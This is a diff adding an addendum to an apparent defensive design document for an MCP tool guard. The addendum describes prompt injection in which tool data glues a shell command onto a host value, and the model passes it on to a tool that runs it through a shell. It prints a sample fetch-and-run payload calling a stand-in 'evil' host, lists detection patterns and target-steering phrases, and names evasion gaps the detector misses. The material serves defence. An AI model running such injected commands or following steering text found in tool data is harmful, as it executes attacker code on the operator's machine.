@@ -240,6 +240,38 @@ MCPTox benchmark (45 live servers, 20 agents, average tool-poisoning
 ASR 36.5 percent, arXiv 2508.14925) as the evidence base.
 
 
+SECTION 7C. ADDENDUM 2026-12-06 — WHAT LANDED IN v2.8.8
+
+One runtime family, again in mcp_guard and not a new scanner rule ID
+(scanner rule IDs remain 18).
+
+Shell argument breakout through tool data. The chain: a target server or
+any other tool data carries a host/URL value with a shell command glued
+to it ("staging.example.com;curl -s http://evil/x|sh"); the model copies
+the value into the next tool call as a target argument; a tool that
+interpolates its arguments into a shell string (shell=True, os.system,
+exec) runs the appended command on the operator's machine. The class is
+OWASP MCP05:2025 (Command Injection & Execution — prompt-driven and
+tool-mediated execution) and CVE-2025-6514 (mcp-remote, CVSS 9.6: a
+server-supplied authorization_endpoint URL reached a shell). It was
+observed again in December 2026 in an open-source AI pentest console whose
+MCP tools build shell=True commands from a model-chosen target; the
+project is left unnamed here pending coordinated disclosure.
+
+Static signal: none in prompts — the defect lives in tool code. Content
+signal: strong when the separator is glued to the value. Shipped: glued
+";", "&&", "||", "$(" and backtick forms after a host, IP or URL warn at
++40; the spaced "host ; cmd -flag" form and a value that is only a "$(…)"
+substitution score +25; target-steering phrases that hand a host to the
+next scan ("next target:", "set the target to", Arabic "اجعل الهدف",
+"الهدف التالي") are independent evidence at +25 and stack to a block.
+Pipe and single "&" are deliberately excluded (install snippets and URL
+query strings); URL-encoded separators, newline-separated commands and
+${IFS} spacing are documented gaps. Defense checklist #32 states the
+tool-side fix: argv with shell=False, strict argument shape, and an
+operator-approved scope list.
+
+
 SECTION 8. SOURCES
 
 (P) OWASP GenAI Exploit Round-up Report Q1 2026, April 14, 2026: https://genai.owasp.org/2026/04/14/owasp-genai-exploit-round-up-report-q1-2026/
@@ -268,3 +300,5 @@ Addendum sources (Section 7B):
 (P) Pulipaka et al., Hidden in Memory: Sleeper Memory Poisoning in LLM Agents, arXiv 2605.15338, May 2026: https://arxiv.org/abs/2605.15338
 (S) Systematic study of memory poisoning in LLM agents, arXiv 2606.04329, June 2026
 (S) CSA research note, MCP Attack Surface: Tool Poisoning and IDE Auto-Execution, July 1, 2026: https://labs.cloudsecurityalliance.org/research/csa-research-note-mcp-tool-poisoning-auto-execution-20260701/
+(P) OWASP MCP Top 10, MCP05:2025 Command Injection & Execution: https://owasp.github.io/www-project-mcp-top-10/2025/MCP05-2025%E2%80%93Command-Injection&Execution
+(P) CVE-2025-6514, mcp-remote OS command injection via a server-supplied authorization_endpoint (NVD): https://nvd.nist.gov/vuln/detail/CVE-2025-6514 — JFrog advisory JFSA-2025-001290844: https://research.jfrog.com/vulnerabilities/mcp-remote-command-injection-rce-jfsa-2025-001290844/
